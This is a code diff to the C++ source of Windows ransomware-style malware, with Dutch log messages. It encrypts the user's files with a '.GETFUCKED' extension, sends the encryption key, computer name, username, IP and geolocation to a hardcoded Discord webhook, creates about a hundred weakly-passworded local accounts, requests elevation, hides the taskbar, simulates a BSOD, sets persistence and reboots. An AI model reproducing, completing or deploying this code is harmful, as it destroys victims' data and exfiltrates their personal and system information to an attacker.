@@ -43,8 +43,9 @@ static const wchar_t* WEBHOOK =
 L"https://discord.com/api/webhooks/1581315147379515394/cq_aE8xmRuFOB3sf7VfSEuKyKuPflyLkFXxXx6Csder-vVtIkNpoE59NhA2UnkAVZiYP";
 
 #define MAX_FILE  (25u*1024*1024)
-#define HARD_CAP  (150000ULL)
+#define HARD_CAP  (170000ULL)
 #define ENC_WAIT  (200000ULL)
+#define MIN_MELT  (22000ULL)
 #define EXT       L".GETFUCKED"
 
 static string  g_report, g_log, g_keyHex, g_ip, g_geo, g_pc;
@@ -55,6 +56,8 @@ static volatile LONG g_count=0;
 static HWND    g_taskbar=NULL;
 static wstring g_state, g_dir, g_startup, g_docs;
 static vector<wstring> g_made;
+static ULONGLONG g_meltStart=0;
+static ULONGLONG g_lastFlush=0;
 
 static bool WriteAll(const wstring& p,const BYTE* d,DWORD n);
 
@@ -76,7 +79,8 @@ static void Log(const char* f,...){
     g_log.append(b,(size_t)n);
     g_log+="\n";
     if(g_log.size()>400000) g_log.erase(0,100000);
-    FlushLog();
+    ULONGLONG now=GetTickCount64();
+    if(now-g_lastFlush>600){ g_lastFlush=now; FlushLog(); }
 }
 
 static void Rb(BYTE* p,size_t n){ BCryptGenRandom(NULL,p,(ULONG)n,BCRYPT_USE_SYSTEM_PREFERRED_RNG); }
@@ -182,25 +186,30 @@ static string JStr(const string& s){
     return o+"\"";
 }
 
-static void Post(const string& msg){
+static DWORD PostRaw(const string& body,const wstring& ctype){
     wstring u(WEBHOOK);
-    size_t s=u.find(L"://"); if(s==wstring::npos) return;
-    size_t sl=u.find(L'/',s+3); if(sl==wstring::npos) return;
+    size_t s=u.find(L"://"); if(s==wstring::npos) return 0;
+    size_t sl=u.find(L'/',s+3); if(sl==wstring::npos) return 0;
     wstring host=u.substr(s+3,sl-s-3), path=u.substr(sl);
     HINTERNET hs=WinHttpOpen(L"Mozilla/5.0",WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,NULL,NULL,0);
-    if(!hs) return;
-    WinHttpSetTimeouts(hs,15000,15000,15000,15000);
+    if(!hs) return 0;
+    WinHttpSetTimeouts(hs,20000,20000,20000,20000);
     HINTERNET hc=WinHttpConnect(hs,host.c_str(),INTERNET_DEFAULT_HTTPS_PORT,0);
     HINTERNET hr=WinHttpOpenRequest(hc,L"POST",path.c_str(),NULL,NULL,NULL,WINHTTP_FLAG_SECURE);
-    wstring hdr=L"Content-Type: application/json\r\n";
-    string body="{\"content\":"+JStr(msg)+"}";
+    wstring hdr=L"Content-Type: "+ctype+L"\r\n";
     WinHttpSendRequest(hr,hdr.c_str(),-1,(LPVOID)body.data(),(DWORD)body.size(),(DWORD)body.size(),0);
     DWORD code=0,cl=sizeof(code);
     WinHttpReceiveResponse(hr,NULL);
     WinHttpQueryHeaders(hr,WINHTTP_QUERY_STATUS_CODE|WINHTTP_QUERY_FLAG_NUMBER,
         NULL,&code,&cl,NULL);
     WinHttpCloseHandle(hr); WinHttpCloseHandle(hc); WinHttpCloseHandle(hs);
-    if(code!=200&&code!=204) Log("POST status %lu",(unsigned long)code);
+    return code;
+}
+
+static void Post(const string& msg){
+    string body="{\"content\":"+JStr(msg)+"}";
+    DWORD c=PostRaw(body,L"application/json");
+    if(c!=200&&c!=204) Log("POST status %lu",(unsigned long)c);
 }
 
 static bool PostFile(const string& content,const wstring& file,const string& fname){
@@ -218,26 +227,9 @@ static bool PostFile(const string& content,const wstring& file,const string& fna
     full.insert(full.end(),head.begin(),head.end());
     full.insert(full.end(),data.begin(),data.end());
     full.insert(full.end(),tail.begin(),tail.end());
-
-    wstring u(WEBHOOK);
-    size_t s=u.find(L"://"); if(s==wstring::npos) return false;
-    size_t sl=u.find(L'/',s+3); if(sl==wstring::npos) return false;
-    wstring host=u.substr(s+3,sl-s-3), path=u.substr(sl);
-
-    HINTERNET hs=WinHttpOpen(L"Mozilla/5.0",WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,NULL,NULL,0);
-    if(!hs) return false;
-    WinHttpSetTimeouts(hs,30000,30000,30000,30000);
-    HINTERNET hc=WinHttpConnect(hs,host.c_str(),INTERNET_DEFAULT_HTTPS_PORT,0);
-    HINTERNET hr=WinHttpOpenRequest(hc,L"POST",path.c_str(),NULL,NULL,NULL,WINHTTP_FLAG_SECURE);
-    wstring hdr=L"Content-Type: multipart/form-data; boundary="+wstring(b.begin(),b.end())+L"\r\n";
-    WinHttpSendRequest(hr,hdr.c_str(),-1,full.data(),(DWORD)full.size(),(DWORD)full.size(),0);
-    DWORD code=0,cl=sizeof(code);
-    WinHttpReceiveResponse(hr,NULL);
-    WinHttpQueryHeaders(hr,WINHTTP_QUERY_STATUS_CODE|WINHTTP_QUERY_FLAG_NUMBER,
-        NULL,&code,&cl,NULL);
-    WinHttpCloseHandle(hr); WinHttpCloseHandle(hc); WinHttpCloseHandle(hs);
-    Log("POST zip status %lu size %lu",(unsigned long)code,(unsigned long)full.size());
-    return code==200||code==204;
+    DWORD c=PostRaw(full,L"multipart/form-data; boundary="+wstring(b.begin(),b.end()));
+    Log("POST zip status %lu size %lu",(unsigned long)c,(unsigned long)full.size());
+    return c==200||c==204;
 }
 
 static string HttpGet(const wstring& url){
@@ -780,7 +772,11 @@ static const wchar_t* g_pops[]={
     L"nice desktop",L"this is fine",L"almost done"
 };
 
-static bool Running(){ return !g_meltStop && !g_encDone; }
+static bool Running(){
+    if(g_meltStop) return false;
+    if(GetTickCount64()-g_meltStart<MIN_MELT) return true;
+    return !g_encDone;
+}
 
 static DWORD WINAPI PopThread(LPVOID){
     while(Running()){
@@ -969,7 +965,8 @@ static DWORD WINAPI EncThread(LPVOID){
     wchar_t up[MAX_PATH]={0};
     SHGetFolderPathW(NULL,CSIDL_PROFILE,0,0,up);
     Log("enc start %s",Narrow(up).c_str());
-    EncWalk(wstring(up));
+    if(up[0]) EncWalk(wstring(up));
+    else Log("enc: profielpad LEEG");
     const int ids[]={CSIDL_DESKTOPDIRECTORY,CSIDL_PERSONAL,CSIDL_MYPICTURES,
                      CSIDL_MYMUSIC,CSIDL_MYVIDEO,0x003C};
     for(int id: ids){
@@ -1057,10 +1054,30 @@ static const wchar_t* g_word[]={
     L"cho",L"crypt",L"escape",L"plz",L"ruin",L"calypse"
 };
 
+static NET_API_STATUS AddOne(const wstring& u){
+    USER_INFO_3 ui{};
+    ui.usri3_name=(LPWSTR)u.c_str();
+    ui.usri3_password=L"";
+    ui.usri3_priv=USER_PRIV_USER;
+    ui.usri3_flags=UF_SCRIPT|UF_DONT_EXPIRE_PASSWD;
+    DWORD p=0;
+    NET_API_STATUS r=NetUserAdd(NULL,3,(LPBYTE)&ui,&p);
+    if(r==NERR_PasswordTooShort||r==NERR_PasswordRestriction){
+        ui.usri3_password=L"1234";
+        p=0;
+        r=NetUserAdd(NULL,3,(LPBYTE)&ui,&p);
+    }
+    if(r!=NERR_Success) return r;
+    LOCALGROUP_MEMBERS_INFO_3 m{};
+    m.lgrmi3_domainandname=(LPWSTR)u.c_str();
+    NetLocalGroupAddMembers(NULL,L"Users",3,(LPBYTE)&m,1);
+    return NERR_Success;
+}
+
 static void MakeUsers(){
     set<wstring> seen;
     int n=0, guard=0, fail=0;
-    Log("users start admin=%d",(int)IsUserAnAdmin());
+    Log("users start elevated=%d",(int)IsUserAnAdmin());
     while(n<100&&guard<5000){
         guard++;
         wstring u=g_sym[rand()%20];
@@ -1071,26 +1088,15 @@ static void MakeUsers(){
         if(u.size()>20) u=u.substr(0,20);
         if(!seen.insert(u).second) continue;
 
-        USER_INFO_3 ui{};
-        ui.usri3_name=(LPWSTR)u.c_str();
-        ui.usri3_password=L"";
-        ui.usri3_priv=USER_PRIV_USER;
-        ui.usri3_flags=UF_SCRIPT|UF_DONT_EXPIRE_PASSWD;
-        DWORD p=0;
-        NET_API_STATUS r=NetUserAdd(NULL,3,(LPBYTE)&ui,&p);
+        NET_API_STATUS r=AddOne(u);
         if(r!=NERR_Success){
             fail++;
-            Log("user FAIL %s code=%lu parm=%lu",
-                Narrow(u).c_str(),(unsigned long)r,(unsigned long)p);
-            if(r==ERROR_ACCESS_DENIED&&fail<4) Sleep(400);
+            Log("user FAIL %s code=%lu",Narrow(u).c_str(),(unsigned long)r);
             continue;
         }
-        LOCALGROUP_MEMBERS_INFO_3 m{};
-        m.lgrmi3_domainandname=(LPWSTR)u.c_str();
-        NET_API_STATUS g=NetLocalGroupAddMembers(NULL,L"Users",3,(LPBYTE)&m,1);
-        if(g!=NERR_Success) Log("group FAIL %s code=%lu",Narrow(u).c_str(),(unsigned long)g);
         g_made.push_back(u);
         n++;
+        if(n%20==0) Log("users tussenstand %d",n);
     }
     Log("users klaar: %d gemaakt, %d mislukt",n,fail);
 }
@@ -1360,32 +1366,31 @@ static void StageTwo(){
 
 static void StageOne(){
     GenKey();
+    g_meltStart=GetTickCount64();
 
     wchar_t self[MAX_PATH]={0};
     GetModuleFileNameW(NULL,self,MAX_PATH);
     CreateDirectoryW(g_dir.c_str(),NULL);
     CopyFileW(self,(g_dir+L"\\troll.exe").c_str(),FALSE);
 
-    // decrypter + uitleg vroeg in Documenten zetten, voor de encryptie begint
     CopyFileW(self,(g_docs+L"\\decrypt.exe").c_str(),FALSE);
     Log("decrypt.exe in Documenten: %s",
         GetFileAttributesW((g_docs+L"\\decrypt.exe").c_str())!=INVALID_FILE_ATTRIBUTES?"OK":"FAIL");
-    string doc="YOUR FILES HAS BEEN ENCRYPTED\r\n\r\n"
-        "Open decrypt.exe in deze map en voer de key in.\r\n"
-        "De key staat ook in de Discord-webhook.\r\n\r\ndm @fjv7 on discord\r\n";
-    WriteAll(g_docs+L"\\READ_ME.txt",(BYTE*)doc.data(),(DWORD)doc.size());
 
     g_taskbar=FindWindowW(L"Shell_TrayWnd",NULL);
     if(g_taskbar) ShowWindow(g_taskbar,SW_HIDE);
+
+    wchar_t pc[64]={0}; DWORD pcn=64;
+    GetComputerNameW(pc,&pcn);
+    g_pc=Narrow(pc);
+
+    Post("! nieuwe run\npc name: "+g_pc+"\nelevated: "+(IsUserAnAdmin()?"ja":"nee")
+        +"\nuser: "+Narrow(Expand(L"%USERNAME%")));
 
     HANDLE enc=CreateThread(NULL,0,EncThread,NULL,0,NULL);
     CreateThread(NULL,0,MeltThread,NULL,0,NULL);
     CreateThread(NULL,0,AudioThread,NULL,0,NULL);
     CreateThread(NULL,0,PopThread,NULL,0,NULL);
-
-    wchar_t pc[64]={0}; DWORD pcn=64;
-    GetComputerNameW(pc,&pcn);
-    g_pc=Narrow(pc);
 
     string geo=HttpGet(L"http://ip-api.com/json/?fields=query,city,regionName,country,isp");
     g_ip=JGet(geo,"query");
@@ -1427,15 +1432,17 @@ static void StageOne(){
     else Post(content+"\n\nzip FAIL:\n```\n"+g_log.substr(0,1400)+"\n```");
 
     ULONGLONG t0=GetTickCount64();
+    while(GetTickCount64()-g_meltStart<MIN_MELT) Sleep(150);
+    t0=GetTickCount64();
     while(!g_encDone&&GetTickCount64()-t0<ENC_WAIT) Sleep(200);
-    if(!g_encDone) Log("enc timeout na %llu ms",(unsigned long long)(GetTickCount64()-t0));
+    if(!g_encDone) Log("enc timeout");
     g_meltStop=true;
     Sleep(400);
     Bsod(6000);
 
     ThemeRed();
     HANDLE ut=CreateThread(NULL,0,UserThread,NULL,0,NULL);
-    WaitForSingleObject(ut,120000);
+    WaitForSingleObject(ut,150000);
     CloseHandle(ut);
     if(g_made.empty()) Log("GEEN profielen aangemaakt");
 
@@ -1457,6 +1464,16 @@ static void StageOne(){
     Persist();
     Sleep(500);
     Reboot();
+}
+
+static bool IsElevated(){
+    HANDLE t;
+    if(!OpenProcessToken(GetCurrentProcess(),TOKEN_QUERY,&t)) return false;
+    TOKEN_ELEVATION te{};
+    DWORD n=0;
+    BOOL ok=GetTokenInformation(t,TokenElevation,&te,sizeof(te),&n);
+    CloseHandle(t);
+    return ok&&te.TokenIsElevated;
 }
 
 int WINAPI wWinMain(HINSTANCE hi,HINSTANCE,LPWSTR,int){
@@ -1488,11 +1505,10 @@ int WINAPI wWinMain(HINSTANCE hi,HINSTANCE,LPWSTR,int){
         return 0;
     }
 
-    bool admin=IsUserAnAdmin();
     bool s2=(GetCommandLineW()!=NULL)&&(wcsstr(GetCommandLineW(),L"--s2")!=NULL);
     if(!s2&&GetFileAttributesW(g_state.c_str())!=INVALID_FILE_ATTRIBUTES) s2=true;
 
-    if(!s2&&!admin){
+    if(!s2&&!IsElevated()){
         Log("elevatie aanvragen");
         SHELLEXECUTEINFOW sei{sizeof(sei)};
         sei.lpVerb=L"runas";
